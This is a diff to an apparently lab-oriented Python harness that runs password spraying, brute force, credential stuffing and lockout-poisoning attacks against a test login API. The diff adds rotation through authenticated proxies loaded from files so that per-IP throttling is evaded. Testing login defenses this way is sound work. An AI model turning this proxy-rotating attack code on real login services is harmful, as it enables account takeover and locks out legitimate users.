@@ -20,9 +20,12 @@ import urllib.error
 import urllib.parse
 import urllib.request
 from datetime import datetime
+from pathlib import Path
 
 VERSION = "1.0"
 DEFAULT_TARGET = "http://127.0.0.1:8000"
+PROXY_FILE = Path(__file__).with_name("proxy.txt")
+STICKY_PROXY_FILE = Path(__file__).with_name("sticky_proxy.txt")
 
 # Windows consoles/pipes often default to cp1252; the console uses box drawing.
 for _stream in (sys.stdout, sys.stderr):
@@ -31,10 +34,13 @@ for _stream in (sys.stdout, sys.stderr):
             _stream.reconfigure(encoding="utf-8", errors="replace")
         except (OSError, ValueError):
             pass
-TARGET_USER = "user01"
+TARGET_USER = "xuanphong01"
 KNOWN_PASSWORD = "Summer2026!"
 STUFF_PASSWORD = "Leaked#2026"
-DEFAULT_USERS = ["user%02d" % i for i in range(1, 8)]
+DEFAULT_USERS = [
+    "xuanphong01", "minhquan02", "hoangnam03", "thuyduong04",
+    "quocbao05", "ngocanh06", "vietlong07",
+]
 
 
 # --------------------------------------------------------------------------- color
@@ -101,9 +107,35 @@ class ApiError(RuntimeError):
 
 
 class Api:
-    def __init__(self, base: str, timeout: float = 10.0) -> None:
+    def __init__(self, base: str, timeout: float = 10.0,
+                 proxies: list[str] | None = None, fixed_proxy: bool = False,
+                 proxy_sequence: list[int] | None = None) -> None:
         self.base = base.rstrip("/")
         self.timeout = timeout
+        self.proxies = proxies or []
+        self.fixed_proxy = fixed_proxy
+        self.proxy_sequence = proxy_sequence
+        self._proxy_index = 0
+
+    def set_proxy_sequence(self, sequence: list[int] | None) -> None:
+        self.proxy_sequence = sequence
+        self._proxy_index = 0
+
+    def _open(self):
+        if not self.proxies:
+            return urllib.request.urlopen
+        if self.fixed_proxy:
+            proxy_index = 0
+        elif self.proxy_sequence:
+            proxy_index = self.proxy_sequence[self._proxy_index % len(self.proxy_sequence)]
+            self._proxy_index += 1
+        else:
+            proxy_index = self._proxy_index % len(self.proxies)
+            self._proxy_index += 1
+        proxy = self.proxies[proxy_index]
+        return urllib.request.build_opener(
+            urllib.request.ProxyHandler({"http": proxy, "https": proxy})
+        ).open
 
     def _request(self, method: str, path: str, body: dict | None = None,
                  headers: dict | None = None) -> tuple[int, dict]:
@@ -121,7 +153,7 @@ class Api:
             self.base + path, data=data, method=method, headers=hdrs
         )
         try:
-            with urllib.request.urlopen(request, timeout=self.timeout) as response:
+            with self._open()(request, timeout=self.timeout) as response:
                 raw = response.read()
                 return response.status, json.loads(raw.decode("utf-8") or "{}")
         except urllib.error.HTTPError as exc:
@@ -142,13 +174,12 @@ class Api:
     def state(self) -> dict:
         return self._request("GET", "/api/state")[1]
 
-    def login(self, username: str, password: str, source: str,
+    def login(self, username: str, password: str,
               surface: str = "api") -> tuple[int, dict]:
         return self._request(
             "POST",
             "/api/login",
-            {"username": username, "password": password, "source": source, "surface": surface},
-            {"X-Demo-Source": source},
+            {"username": username, "password": password, "surface": surface},
         )
 
     def me(self, token: str) -> tuple[int, dict]:
@@ -212,10 +243,10 @@ def short(text: str, width: int) -> str:
     return text if len(text) <= width else text[: width - 1] + "…"
 
 
-def attempt(api: Api, user: str, password: str, source: str,
+def attempt(api: Api, user: str, password: str,
             args: argparse.Namespace, surface: str = "api") -> tuple[int, dict]:
     started = time.perf_counter()
-    status, body = api.login(user, password, source, surface)
+    status, body = api.login(user, password, surface)
     elapsed = (time.perf_counter() - started) * 1000
     status_text = {
         200: ok("200"),
@@ -233,7 +264,7 @@ def attempt(api: Api, user: str, password: str, source: str,
         extra = dim(" session issued")
     stamp = datetime.now().strftime("%H:%M:%S")
     print(
-        f"  [{dim(stamp)}] {info(short(source, 15)):<24} "
+        f"  [{dim(stamp)}] {info('proxy' if api.proxies else 'local IP'):<24} "
         f"{bold(short(user, 10)):<12} {short(password, 18):<20} "
         f"→ {status_text} {result:<19}{extra} {dim(f'{elapsed:.0f}ms')}"
     )
@@ -301,18 +332,16 @@ def reset_lab(api: Api, defense: str, label: str) -> None:
 def run_spray(api: Api, args: argparse.Namespace, defense: str,
               act: tuple[int, int] | None = None) -> dict:
     if act:
-        act_header(*act, "PASSWORD SPRAY // 2 SOURCE IPs",
+        act_header(*act, "PASSWORD SPRAY // REAL CLIENT IPs",
                    "one candidate password across every account; target is tried last")
     reset_lab(api, defense, "Password spray - one candidate across 7 accounts")
     users = [u for u in args.users if u != args.target_user]
     users.append(args.target_user)  # victim is always tried last
-    sources = ["10.20.0.10", "10.20.0.11"]
-    print(f"  {dim('[*]')} candidate {bad(args.password)} · sources {info(', '.join(sources))}")
+    print(f"  {dim('[*]')} candidate {bad(args.password)} · IP comes from the connection")
     target_status = None
     target_body: dict = {}
-    for index, user in enumerate(users):
-        source = sources[index % len(sources)]
-        status, body = attempt(api, user, args.password, source, args)
+    for user in users:
+        status, body = attempt(api, user, args.password, args)
         if user == args.target_user:
             target_status, target_body = status, body
     telemetry(api)
@@ -333,18 +362,18 @@ def run_brute(api: Api, args: argparse.Namespace, defense: str,
               act: tuple[int, int] | None = None) -> dict:
     if act:
         act_header(*act, "SINGLE-ACCOUNT BRUTE FORCE",
-                   "5 guesses from one IP, then source rotation; target guessed correctly last")
+                   "5 guesses from the connection, then a final valid password")
     reset_lab(api, defense, "Single-account brute force - throttle vs velocity")
     target = args.target_user
-    print(f"  {dim('[*]')} target {bold(target)} · 5 wrong guesses from {info('10.30.0.1')}")
+    print(f"  {dim('[*]')} target {bold(target)} · 5 wrong guesses from the real client IP")
     for i in range(5):
-        attempt(api, target, f"Guess#2026-{i:02d}", "10.30.0.1", args)
+        attempt(api, target, f"Guess#2026-{i:02d}", args)
     print(f"  {dim('[*]')} 6th attempt from the same IP (v2 should answer 429)")
-    attempt(api, target, "Guess#2026-06", "10.30.0.1", args)
-    print(f"  {dim('[*]')} one more wrong guess from a second IP (pushes velocity over 5)")
-    attempt(api, target, "Guess#2026-07", "10.30.0.2", args)
-    print(f"  {dim('[*]')} correct password from a third IP")
-    status, body = attempt(api, target, args.password, "10.30.0.3", args)
+    attempt(api, target, "Guess#2026-06", args)
+    print(f"  {dim('[*]')} one more wrong guess")
+    attempt(api, target, "Guess#2026-07", args)
+    print(f"  {dim('[*]')} correct password from the real client IP")
+    status, body = attempt(api, target, args.password, args)
     telemetry(api)
     if status == 200:
         verdict("BYPASSED", C.RED, f"correct password accepted for {target}; no campaign")
@@ -362,13 +391,12 @@ def run_slow(api: Api, args: argparse.Namespace, defense: str,
         act_header(*act, "LOW-AND-SLOW SPRAY",
                    "one candidate every 10 simulated seconds; v1's 60s window forgets it")
     reset_lab(api, defense, "Low-and-slow spray - 10s virtual spacing")
-    for index, user in enumerate(("user02", "user03", "user04", "user05")):
-        source = f"10.40.0.{10 + index}"
-        attempt(api, user, args.password, source, args)
+    for index, user in enumerate(("minhquan02", "hoangnam03", "thuyduong04", "quocbao05")):
+        attempt(api, user, args.password, args)
         api.advance(10)
         print(f"  {dim('[~]')} simulated clock advanced +10s")
     print(f"  {dim('[*]')} target {bold(args.target_user)} after the slow round")
-    status, body = attempt(api, args.target_user, args.password, "10.40.0.50", args)
+    status, body = attempt(api, args.target_user, args.password, args)
     telemetry(api)
     if status == 200:
         verdict("BYPASSED", C.RED, "slow spray stayed under the 60s graph window")
@@ -387,12 +415,12 @@ def run_stuff(api: Api, args: argparse.Namespace, defense: str,
                    "five accounts share one leaked password; each login comes from a new IP")
     reset_lab(api, defense, "Credential stuffing - 5 accounts share a leaked password")
     api.prepare("stuff")
-    print(f"  {dim('[*]')} leaked password {bad(STUFF_PASSWORD)} seeded on user02..user06")
-    accounts = ("user02", "user03", "user04", "user05", "user06")
+    print(f"  {dim('[*]')} leaked password {bad(STUFF_PASSWORD)} seeded on minhquan02..ngocanh06")
+    accounts = ("minhquan02", "hoangnam03", "thuyduong04", "quocbao05", "ngocanh06")
     tokens: dict[str, str] = {}
     statuses = []
-    for index, user in enumerate(accounts):
-        status, body = attempt(api, user, STUFF_PASSWORD, f"10.50.0.{10 + index}", args)
+    for user in accounts:
+        status, body = attempt(api, user, STUFF_PASSWORD, args)
         statuses.append(status)
         if status == 200 and body.get("session_token"):
             tokens[user] = body["session_token"]
@@ -414,15 +442,12 @@ def run_stuff(api: Api, args: argparse.Namespace, defense: str,
     return {"outcome": "SUCCEEDED", "status": statuses[-1], "revoked": 0}
 
 
-def _poison_events() -> list[tuple[str, str, str]]:
+def _poison_events() -> list[tuple[str, str]]:
     return [
-        ("10.60.0.1", "user01", "PoisonA1!"),
-        ("10.60.0.1", "acctX", "PoisonA2!"),
-        ("10.60.0.2", "user01", "PoisonB1!"),
-        ("10.60.0.2", "acctX", "PoisonB2!"),
-        ("10.60.0.2", "acctY", "PoisonB3!"),
-        ("10.60.0.3", "acctX", "PoisonC1!"),
-        ("10.60.0.3", "acctY", "PoisonC2!"),
+        ("xuanphong01", "PoisonA1!"), ("acctX", "PoisonA2!"),
+        ("xuanphong01", "PoisonB1!"), ("acctX", "PoisonB2!"),
+        ("acctY", "PoisonB3!"), ("acctX", "PoisonC1!"),
+        ("acctY", "PoisonC2!"),
     ]
 
 
@@ -432,11 +457,13 @@ def run_poison(api: Api, args: argparse.Namespace, defense: str,
         act_header(*act, "LOCKOUT POISONING",
                    "7 failures, 3 IPs, 2 fake usernames + the victim; no valid credential needed")
     reset_lab(api, defense, "Lockout poisoning - 7 failures, 3 sources, 2 decoy usernames")
-    print(f"  {dim('[*]')} spraying distinct wrong passwords at user01 + acctX + acctY")
-    for source, user, password in _poison_events():
-        attempt(api, user, password, source, args)
+    if len(api.proxies) >= 4:
+        api.set_proxy_sequence([0, 0, 1, 1, 1, 2, 2, 3])
+    print(f"  {dim('[*]')} spraying distinct wrong passwords at xuanphong01 + acctX + acctY")
+    for user, password in _poison_events():
+        attempt(api, user, password, args)
     print(f"  {dim('[*]')} victim {bold(args.target_user)} now logs in with the real password")
-    status, body = attempt(api, args.target_user, args.password, "10.60.0.50", args)
+    status, body = attempt(api, args.target_user, args.password, args)
     telemetry(api)
     if status == 202:
         verdict("VICTIM LOCKED OUT", C.RED, "7 attacker requests forced MFA on the real account")
@@ -444,11 +471,13 @@ def run_poison(api: Api, args: argparse.Namespace, defense: str,
 
     if defense == "v2":
         print()
-        print(f"  {dim('[*]')} phase 2: same WRONG password on user01 + acctX + acctY")
+        print(f"  {dim('[*]')} phase 2: same WRONG password on xuanphong01 + acctX + acctY")
         reset_lab(api, "v2", "Same-wrong-password poisoning - real-tag binding")
-        for index, user in enumerate(("user01", "acctX", "acctY")):
-            attempt(api, user, "Poison2026!", f"10.61.0.{10 + index}", args)
-        status2, _ = attempt(api, args.target_user, args.password, "10.61.0.50", args)
+        if len(api.proxies) >= 4:
+            api.set_proxy_sequence([0, 1, 2, 3])
+        for index, user in enumerate(("xuanphong01", "acctX", "acctY")):
+            attempt(api, user, "Poison2026!", args)
+        status2, _ = attempt(api, args.target_user, args.password, args)
         telemetry(api)
         if status2 == 200:
             verdict("POISONING FAILED — VICTIM OK", C.GREEN,
@@ -469,12 +498,12 @@ def run_waitout(api: Api, args: argparse.Namespace, defense: str,
     if defense == "v1":
         reset_lab(api, "v1", "Wait-out v1 - 60s graph window")
         print(f"  {dim('[*]')} building a classic campaign with the 7-event poison pattern")
-        for source, user, password in _poison_events():
-            attempt(api, user, password, source, args)
-        first, _ = attempt(api, args.target_user, args.password, "10.70.0.50", args)
+        for user, password in _poison_events():
+            attempt(api, user, password, args)
+        first, _ = attempt(api, args.target_user, args.password, args)
         print(f"  {dim('[*]')} first victim login: {bold(first)} · advancing +61 simulated seconds")
         api.advance(61)
-        second, _ = attempt(api, args.target_user, args.password, "10.70.0.51", args)
+        second, _ = attempt(api, args.target_user, args.password, args)
         telemetry(api)
         if first == 202 and second == 200:
             verdict("WAIT-OUT BYPASSED", C.RED, "61 seconds erased the campaign; MFA gate disappeared")
@@ -483,15 +512,15 @@ def run_waitout(api: Api, args: argparse.Namespace, defense: str,
         return {"outcome": "HELD", "status": second}
 
     reset_lab(api, "v2", "Wait-out v2 - sticky flag TTL")
-    print(f"  {dim('[*]')} arming the fingerprint with one failure on user02")
-    attempt(api, "user02", args.password, "10.70.0.10", args)
-    first, _ = attempt(api, args.target_user, args.password, "10.70.0.50", args)
+    print(f"  {dim('[*]')} arming the fingerprint with one failure on minhquan02")
+    attempt(api, "minhquan02", args.password, args)
+    first, _ = attempt(api, args.target_user, args.password, args)
     print(f"  {dim('[*]')} first victim login: {bold(first)} · advancing +61 simulated seconds")
     api.advance(61)
-    second, _ = attempt(api, args.target_user, args.password, "10.70.0.51", args)
+    second, _ = attempt(api, args.target_user, args.password, args)
     print(f"  {dim('[*]')} still {bold(second)} · advancing +1801 simulated seconds (past 30m TTL)")
     api.advance(1801)
-    third, _ = attempt(api, args.target_user, args.password, "10.70.0.52", args)
+    third, _ = attempt(api, args.target_user, args.password, args)
     telemetry(api)
     if first == 202 and second == 202 and third == 200:
         verdict("STICKY FLAG HELD 61s, EXPIRED AT 30m", C.YELLOW,
@@ -562,6 +591,37 @@ def run_chain(api: Api, args: argparse.Namespace) -> dict:
 def parse_users(raw: str) -> list[str]:
     users = [part.strip() for part in raw.split(",") if part.strip()]
     return users or list(DEFAULT_USERS)
+
+
+def load_proxies(path: str | None) -> list[str]:
+    if not path:
+        return []
+    proxies = []
+    with open(path, encoding="utf-8") as handle:
+        for line_number, raw in enumerate(handle, 1):
+            line = raw.strip()
+            if not line or line.startswith("#"):
+                continue
+            if "@" in line:
+                credentials, endpoint = line.rsplit("@", 1)
+                user, separator, password = credentials.partition(":")
+                host, separator2, port = endpoint.rpartition(":")
+                parts = [host, port, user, password] if separator and separator2 else []
+            else:
+                parts = line.split(":", 3)
+            if (len(parts) != 4 or not parts[0] or not parts[1].isdigit()
+                    or not parts[2] or not parts[3]):
+                raise ValueError(
+                    f"invalid proxy format at {path}:{line_number}; "
+                    "expected host:port:user:password"
+                )
+            host, port, username, password = parts
+            user = urllib.parse.quote(username, safe="")
+            secret = urllib.parse.quote(password, safe="")
+            proxies.append(f"http://{user}:{secret}@{host}:{port}")
+    if not proxies:
+        raise ValueError(f"proxy file is empty: {path}")
+    return proxies
 
 
 def normalize_target(target: str) -> str:
@@ -635,8 +695,15 @@ def main(argv: list[str] | None = None) -> int:
     if args.target_user not in args.users:
         args.users.append(args.target_user)
 
+    try:
+        proxy_file = STICKY_PROXY_FILE if args.mode in ("brute", "poison") else PROXY_FILE
+        args.proxies = load_proxies(str(proxy_file))
+    except (OSError, ValueError) as exc:
+        parser.error(str(exc))
+
     banner(args.target, args.defense if args.mode != "chain" else "v1 → v2", args.mode)
-    api = Api(args.target, timeout=args.timeout)
+    api = Api(args.target, timeout=args.timeout, proxies=args.proxies,
+              fixed_proxy=args.mode == "brute")
     try:
         state = api.state()
     except ApiError as exc:
